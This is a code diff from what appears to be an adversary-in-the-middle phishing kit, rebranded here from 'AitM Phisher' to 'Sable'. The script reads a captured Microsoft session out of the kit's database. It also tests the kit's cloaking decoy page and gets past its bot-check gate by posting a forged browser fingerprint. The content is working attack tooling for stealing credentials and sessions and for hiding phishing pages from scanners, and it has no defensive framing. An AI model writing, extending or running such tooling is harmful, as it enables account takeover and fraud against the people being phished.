@@ -13,12 +13,12 @@ const Database = require('better-sqlite3');
 
 const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36';
 const APPDATA = process.env.APPDATA;
-const setup = JSON.parse(fs.readFileSync(path.join(APPDATA, 'AitM Phisher', 'data', 'setup.json'), 'utf8'));
+const setup = JSON.parse(fs.readFileSync(path.join(APPDATA, 'Sable', 'data', 'setup.json'), 'utf8'));
 const BASE = setup.baseDomain;
 const PORT = setup.httpsPort;
-const CA = fs.readFileSync(path.join(APPDATA, 'AitM Phisher', 'certs', 'ca.pem'));
+const CA = fs.readFileSync(path.join(APPDATA, 'Sable', 'certs', 'ca.pem'));
 
-const appDb = new Database(path.join(APPDATA, 'AitM Phisher', 'data', 'aitm.sqlite'), { readonly: true });
+const appDb = new Database(path.join(APPDATA, 'Sable', 'data', 'sable.sqlite'), { readonly: true });
 const session = appDb.prepare("SELECT * FROM sessions WHERE phishlet='microsoft' AND status='captured' ORDER BY last_seen DESC LIMIT 1").get();
 if (!session) { console.error('no captured microsoft session'); process.exit(1); }
 const snap = appDb.prepare('SELECT * FROM snapshots WHERE session_id=? ORDER BY at DESC LIMIT 1').get(session.id);
@@ -56,7 +56,7 @@ function req(host, p, method = 'GET', extra = {}, body, port = PORT) {
   const engine = new Engine({
     root: path.resolve(__dirname, '..'),
     dataDir,
-    certDir: path.join(APPDATA, 'AitM Phisher', 'certs'),
+    certDir: path.join(APPDATA, 'Sable', 'certs'),
     phishletDir: path.resolve(__dirname, '..', 'phishlets'),
     baseDomain: BASE, httpsPort: PORT, httpPort: setup.httpPort,
     openExternal: async () => {}
@@ -99,14 +99,14 @@ function req(host, p, method = 'GET', extra = {}, body, port = PORT) {
     if (res.body && /Page not found/.test(res.body)) console.log('   >> DECOY PAGE (cloak 404)');
     if (res.body && /Checking your browser/.test(res.body)) {
       const n = /nonce:\s*"([^"]+)"/.exec(res.body);
-      console.log('   >> CHALLENGE page; solving /.aitm/fp');
+      console.log('   >> CHALLENGE page; solving /.sable/fp');
       if (n) {
-        const fp = await req(host, '/.aitm/fp', 'POST', { 'content-type': 'application/json' }, JSON.stringify({
+        const fp = await req(host, '/.sable/fp', 'POST', { 'content-type': 'application/json' }, JSON.stringify({
           nonce: n[1], returnTo: p, canvas: 'abcdefghijklmnopqrst', webglVendor: 'Google Inc. (NVIDIA)',
           webglRenderer: 'ANGLE (NVIDIA)', pluginCount: 5, timezoneOffset: 300, webdriver: false,
           languages: ['en-US'], hardwareConcurrency: 16, deviceMemory: 8, ua: UA
         }));
-        console.log(`   >> /.aitm/fp -> ${fp.status}`);
+        console.log(`   >> /.sable/fp -> ${fp.status}`);
         continue; // re-request the same path now that the gate cookie is set
       }
     }
